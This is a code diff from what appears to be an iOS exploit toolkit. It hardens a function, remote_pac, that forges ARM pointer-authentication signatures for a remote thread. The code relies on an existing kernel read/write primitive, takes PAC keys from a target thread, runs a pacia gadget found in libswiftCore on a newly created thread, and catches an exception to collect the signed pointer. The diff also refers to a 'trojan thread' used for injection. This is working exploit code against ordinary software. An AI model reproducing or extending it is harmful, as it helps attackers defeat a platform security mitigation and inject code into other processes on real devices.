@@ -64,7 +64,7 @@ uint64_t find_pacia_gadget(void)
         0xAA1003E0,   // mov x0, x16
         0xD65F03C0    // ret
     };
-    void *sym = dlsym(RTLD_DEFAULT, "$sSwySWSnySiGciM");    //dsc's /usr/lib/swift/libswiftCore.dylib; Swift.UnsafeMutableRawBufferPointer.subscript.modify : (Swift.Range<Swift.Int>) -> Swift.UnsafeRawBufferPointer
+    void *sym = dlsym(RTLD_DEFAULT, "$sSwySWSnySiGciM");    //dsc's /usr/lib/swift/libswiftCore.dylib; Swift.UnsafeMutableRawBufferPointer.subscript.modify : (Swift.Range<Swift.Int>) -> Swift.UnsafeMutableRawBufferPointer
     if (!sym) {
         printf("[%s:%d] $sSwySWSnySiGciM symbol not found\n", __FUNCTION__, __LINE__);
         return 0;
@@ -94,49 +94,77 @@ void pac_cleanup(mach_port_t pacThread, mach_port_t exceptionPort, void *stack)
 uint64_t remote_pac(uint64_t remoteThreadAddr, uint64_t address, uint64_t modifier) {
     if(!gIsPACSupported)
         return address;
-    
+
     if(!g_RC_gadgetPacia) {
         uint64_t gadgetAddr = find_pacia_gadget();
         if(gadgetAddr == 0) {
             printf("[%s:%d] find_pacia_gadget failed\n", __FUNCTION__, __LINE__);
-            return -1;
+            remote_call_note_last_error("remote_pac: find_pacia_gadget failed");
+            return 0;
         }
         g_RC_gadgetPacia = gadgetAddr;
     }
-    
+
     address = native_strip(address);
-    
-    uint64_t keyA = thread_get_rop_pid(remoteThreadAddr);
-    uint64_t keyB = thread_get_jop_pid(remoteThreadAddr);
-    
+
+    if (!kexploit_krw_ready()) {
+        printf("[%s:%d] KRW not ready — refusing to sign\n", __FUNCTION__, __LINE__);
+        remote_call_note_last_error("remote_pac: KRW unavailable");
+        return 0;
+    }
+
+    // Prefer the session's cached keys (captured while the trojan thread was
+    // provably alive/trapped). Fall back to reading from the supplied thread.
+    uint64_t keyA = 0, keyB = 0;
+    if (!remote_call_get_cached_pac_keys(&keyA, &keyB)) {
+        keyA = thread_get_rop_pid(remoteThreadAddr);
+        keyB = thread_get_jop_pid(remoteThreadAddr);
+    }
+    if (!keyA && !keyB) {
+        char msg[256];
+        snprintf(msg, sizeof(msg), "remote_pac: PAC keys are zero (thread=0x%llx) — refusing to sign",
+                 remoteThreadAddr);
+        printf("[%s:%d] %s\n", __FUNCTION__, __LINE__, msg);
+        remote_call_note_last_error(msg);
+        return 0;
+    }
+
     mach_port_t pacThread = MACH_PORT_NULL;
     kern_return_t kr = thread_create(mach_task_self_, &pacThread);
     if(kr != KERN_SUCCESS) {
         printf("[%s:%d] thread_create failed, kr = %s (0x%x)\n", __FUNCTION__, __LINE__, mach_error_string(kr), kr);
-        return -1;
+        remote_call_note_last_error("remote_pac: thread_create failed");
+        return 0;
     }
-    
+
     void* stack = malloc(0x4000);
+    if (!stack) {
+        printf("[%s:%d] stack alloc failed\n", __FUNCTION__, __LINE__);
+        pac_cleanup(pacThread, MACH_PORT_NULL, NULL);
+        remote_call_note_last_error("remote_pac: stack alloc failed");
+        return 0;
+    }
     memset(stack, 0, 0x4000);
     uint64_t sp = (uint64_t)(uintptr_t)stack + 0x2000;
-    
+
     arm_thread_state64_internal state;
     memset(&state, 0, sizeof(state));
     state.__sp = sp;
     state.__pc = pacia(g_RC_gadgetPacia, ptrauth_string_discriminator("pc"));
     state.__lr = pacia(0x401, ptrauth_string_discriminator("lr"));
-    
+
     state.__x[0]  = 0;
     state.__x[1]  = address;
     state.__x[2]  = modifier;
     state.__x[3]  = (uint64_t)pacThread;
     state.__x[16] = address;
     state.__x[17] = modifier;
-    
+
     mach_port_t exceptionPort = create_exception_port();
     if (!exceptionPort) {
         printf("[%s:%d] create_exception_port failed\n", __FUNCTION__, __LINE__);
         pac_cleanup(pacThread, MACH_PORT_NULL, stack);
+        remote_call_note_last_error("remote_pac: create_exception_port failed");
         return 0;
     }
 
@@ -148,43 +176,70 @@ uint64_t remote_pac(uint64_t remoteThreadAddr, uint64_t address, uint64_t modifi
     if (kr != KERN_SUCCESS) {
         printf("[%s:%d] thread_set_exception_ports failed: 0x%x (%s)\n", __FUNCTION__, __LINE__, kr, mach_error_string(kr));
         pac_cleanup(pacThread, exceptionPort, stack);
+        remote_call_note_last_error("remote_pac: thread_set_exception_ports failed");
         return 0;
     }
-    
+
     uint64_t pacThreadAddr = task_get_ipc_port_kobject(task_self(), pacThread);
     if (!pacThreadAddr) {
         printf("[%s:%d] task_get_ipc_port_kobject failed\n", __FUNCTION__, __LINE__);
         pac_cleanup(pacThread, exceptionPort, stack);
+        remote_call_note_last_error("remote_pac: task_get_ipc_port_kobject failed");
         return 0;
     }
-    
+
     if (!thread_set_state_wrapper(pacThread, pacThreadAddr, &state)) {
         printf("[%s:%d] thread_set_state_wrapper failed\n", __FUNCTION__, __LINE__);
         pac_cleanup(pacThread, exceptionPort, stack);
+        remote_call_note_last_error("remote_pac: thread_set_state_wrapper failed");
         return 0;
     }
-    
-    thread_set_pac_keys(pacThreadAddr, keyA, keyB);
-    
+
+    // Never sign with unverified keys: the result would carry a bad signature.
+    if (!thread_set_pac_keys(pacThreadAddr, keyA, keyB)) {
+        char msg[256];
+        snprintf(msg, sizeof(msg), "remote_pac: thread_set_pac_keys not verified thread=0x%llx keyA=0x%llx keyB=0x%llx",
+                 remoteThreadAddr, keyA, keyB);
+        printf("[%s:%d] %s\n", __FUNCTION__, __LINE__, msg);
+        pac_cleanup(pacThread, exceptionPort, stack);
+        remote_call_note_last_error(msg);
+        return 0;
+    }
+
     kr = thread_resume(pacThread);
     if (kr != KERN_SUCCESS) {
         printf("[%s:%d] thread_resume failed: 0x%x (%s)\n", __FUNCTION__, __LINE__, kr, mach_error_string(kr));
         pac_cleanup(pacThread, exceptionPort, stack);
+        remote_call_note_last_error("remote_pac: thread_resume failed");
         return 0;
     }
-    
+
     ExceptionMessage exc;
     memset(&exc, 0, sizeof(exc));
 
-    if (!wait_exception(exceptionPort, &exc, 100, false)) {
-        printf("[%s:%d] wait_exception failed\n", __FUNCTION__, __LINE__);
+    if (!wait_exception(exceptionPort, &exc, 1000, false)) {
+        char msg[256];
+        snprintf(msg, sizeof(msg), "remote_pac timeout thread=0x%llx addr=0x%llx mod=0x%llx keyA=0x%llx keyB=0x%llx gadget=0x%llx",
+                 remoteThreadAddr, address, modifier, keyA, keyB, g_RC_gadgetPacia);
+        printf("[%s:%d] %s\n", __FUNCTION__, __LINE__, msg);
+        remote_call_note_last_error(msg);
         pac_cleanup(pacThread, exceptionPort, stack);
         return 0;
     }
-    
+
     uint64_t signedAddress = exc.threadState.__x[16];
+    if (signedAddress == 0 || signedAddress == address ||
+        native_strip(signedAddress) != address) {
+        char msg[256];
+        snprintf(msg, sizeof(msg), "remote_pac bad result thread=0x%llx in=0x%llx out=0x%llx mod=0x%llx keyA=0x%llx keyB=0x%llx gadget=0x%llx",
+                 remoteThreadAddr, address, signedAddress, modifier, keyA, keyB, g_RC_gadgetPacia);
+        printf("[%s:%d] %s\n", __FUNCTION__, __LINE__, msg);
+        remote_call_note_last_error(msg);
+        pac_cleanup(pacThread, exceptionPort, stack);
+        return 0;
+    }
 
     pac_cleanup(pacThread, exceptionPort, stack);
-    
+
     return signedAddress;
 }
